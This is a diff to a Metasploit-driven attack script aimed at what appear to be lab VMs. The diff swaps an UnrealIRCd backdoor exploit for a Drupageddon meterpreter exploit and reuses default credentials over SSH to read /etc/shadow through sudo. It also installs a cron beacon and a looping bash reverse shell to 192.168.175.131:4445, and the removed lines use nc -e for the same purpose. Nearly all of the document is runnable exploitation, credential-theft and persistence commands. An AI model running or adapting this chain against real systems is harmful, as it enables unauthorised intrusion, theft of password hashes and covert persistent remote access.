@@ -35,29 +35,30 @@ use auxiliary/scanner/ssh/ssh_version
 run
 sleep 3
 
-echo === 4.3 initial exploitation unreal_ircd backdoor 6667 ===
-use exploit/unix/irc/unreal_ircd_3281_backdoor
-set PAYLOAD cmd/unix/reverse
-set RPORT 6667
+echo === 4.3 initial foothold drupal_drupageddon 80 ===
+use exploit/multi/http/drupal_drupageddon
+set PAYLOAD php/meterpreter/reverse_tcp
+set RPORT 80
+set TARGETURI /drupal/
 run
-sleep 25
+sleep 30
 sessions -l
 
 echo === 4.4 enumeration: own console, see 4.4 block below ===
 
 echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
 use auxiliary/scanner/ssh/ssh_login
-set USERNAME msfadmin
-set PASSWORD msfadmin
+set USERNAME vagrant
+set PASSWORD vagrant
 set STOP_ON_SUCCESS true
 set CreateSession true
 run
 sleep 10
 sessions -l
 sessions -i 2 -c "id"
-sessions -i 2 -c "echo msfadmin | sudo -S -l 2>&1 | tail -6"
-sessions -i 2 -c "echo msfadmin | sudo -S -i id 2>&1 | tail -2"
-sessions -i 2 -c "echo msfadmin | sudo -S head -3 /etc/shadow 2>&1"
+sessions -i 2 -c "echo vagrant | sudo -S -l 2>&1 | tail -6"
+sessions -i 2 -c "echo vagrant | sudo -S -i id 2>&1 | tail -2"
+sessions -i 2 -c "echo vagrant | sudo -S head -3 /etc/shadow 2>&1"
 echo === 4.4 users, services and home from the SSH foothold ===
 sessions -i 2 -c "id; echo ---users; cut -d: -f1 /etc/passwd | head -18; echo ---services; netstat -ant | head -14; echo ---home; ls -la /home"
 
@@ -74,14 +75,14 @@ echo === 4.5 does cron actually run a job here ===
 sleep 100
 sessions -i 2 -c "date -u; cat /tmp/cron-test.txt 2>/dev/null || echo NO_CRON_RUN; tail -8 /var/log/syslog 2>/dev/null | grep -i cron"
 echo === 4.5 can the target reach the C2 port ===
-sessions -i 2 -c "timeout 8 bash -c 'echo hello > /dev/tcp/192.168.175.131/4445'; echo devtcp_rc=$?; (timeout 6 nc 192.168.175.131 4445 -e /bin/sh >/dev/null 2>&1 &); sleep 2; echo nc_test_started"
+sessions -i 2 -c "timeout 8 bash -c 'echo hello > /dev/tcp/192.168.175.131/4445'; echo devtcp_rc=$?; (bash -c 'bash -i >& /dev/tcp/192.168.175.131/4445 0>&1' >/dev/null 2>&1 &); sleep 2; echo nc_test_started"
 echo === 4.5 install the beacon ===
-sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/nc 192.168.175.131 4445 -e /bin/bash') | crontab -; echo ---installed; crontab -l"
+sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---installed; crontab -l"
 echo === 4.5 wait for the beacon to call back by itself ===
 sleep 180
 sessions -l
 echo === 4.5 the reconnecting beacon on the foothold ===
-sessions -i 2 -c "(nohup bash -c 'while true; do nc 192.168.175.131 4445 -e /bin/bash; sleep 20; done' >/dev/null 2>&1 &) ; sleep 2; pgrep -fl '4445' | head -3"
+sessions -i 2 -c "(nohup bash -c 'while true; do bash -i >& /dev/tcp/192.168.175.131/4445 0>&1; sleep 20; done' >/dev/null 2>&1 &) ; sleep 2; pgrep -fl '4445' | head -3"
 sleep 30
 sessions -l
 
@@ -121,7 +122,7 @@ RCEOF
 timeout 300 msfconsole -q -r /tmp/p4enum.rc 2>&1 | tail -120
 echo "enum_rc=$?"
 echo "=== 4.4 enumeration over the SSH foothold ==="
-sshpass -p msfadmin ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 msfadmin@192.168.175.135 'id; echo ---users; cut -d: -f1,3 /etc/passwd | head -18; echo ---services; netstat -ant | head -16; echo ---home; ls -la /home' 2>&1
+sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 vagrant@192.168.175.135 'id; echo ---users; cut -d: -f1,3 /etc/passwd | head -18; echo ---services; netstat -ant | head -16; echo ---home; ls -la /home' 2>&1
 
 pkill -f 'nc -lvnp 9001' 2>/dev/null; sleep 1
 rm -f /tmp/p4-9001-received.txt
